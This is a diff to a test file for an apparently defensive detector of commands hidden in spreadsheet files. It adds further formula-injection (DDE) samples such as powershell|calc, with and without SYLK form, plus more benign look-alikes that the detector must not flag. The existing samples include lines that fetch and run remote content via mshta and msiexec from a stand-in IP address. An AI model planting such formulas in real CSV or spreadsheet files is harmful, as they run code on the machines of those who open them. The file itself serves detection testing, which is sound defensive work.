@@ -449,6 +449,8 @@ SHEETS = {
     "in quotes": "='C:\\Program Files\\a\\mshta.exe'|'http://203.0.113.5/a'!A0",
     "in a sum": f"=1+SUM(2,{_CALC})",
     "with quotes inside": "=powershell|'-c ''iex(1)'''!A0",
+    "one word without quotes": "=1+powershell|calc!A0",
+    "one word without quotes, SYLK": "ID;P\r\nC;Y1;X1;K0;Epowershell|calc.exe!R1C1\r\nE\r\n",
     "installer": "=msiexec|'/i http://203.0.113.5/a.msi /q'!A0",
     "up from the folder of Excel": "=MSEXCEL|'\\..\\..\\..\\Windows\\System32\\cmd.exe /c calc.exe'!''",
 }
@@ -462,7 +464,7 @@ def test_a_command_in_a_sheet_that_is_one_text(signs, form, ending):
 
 
 @pytest.mark.parametrize("form", ["SYLK", "table, formula", "table, text", "XML", "with a path", "in a sum", "installer",
-                                  "with quotes inside", "up from the folder of Excel"])
+                                  "one word without quotes", "with quotes inside", "up from the folder of Excel"])
 def test_a_command_in_a_sheet_named_csv(signs, form):
     assert {"document_command", "script_behaviour"} & signs(SHEETS[form].encode(), ".csv")
 
@@ -475,7 +477,7 @@ def test_the_separator_of_a_list_hides_no_command(signs, text):
 @pytest.mark.parametrize("ending", [".xls", ".slk", ".xml", ".csv", ".doc"])
 @pytest.mark.parametrize("text", [
     "a|b\r\n1|'2'\r\n", "=REUTER|IDN!'EUR=,LAST'", "=winros|'topic 1'!item", "=Excel|'C:\\Data\\[a.xls]b'!R1C1",
-    "Type: dir | 'more' and press Enter!", "sort|'uniq'! it", "=A1&\"|'\"&B1!C1", "ID;P\r\nC;X1;Y1;K\"cmd\"\r\nE\r\n",
+    "Type: dir | 'more' and press Enter!", "sort|'uniq'! it", "Use sh|cmd!", "a,cmd|dir!x", "=cmd|", "=REUTER|IDN!BID", "=A1&\"|'\"&B1!C1", "ID;P\r\nC;X1;Y1;K\"cmd\"\r\nE\r\n",
     "<table><tr><td>=SUM(A1:A3)</td><td>cmd</td></tr></table>"])
 def test_ordinary_sheets_start_nothing(signs, text, ending):
     assert not signs(text.encode(), ending)
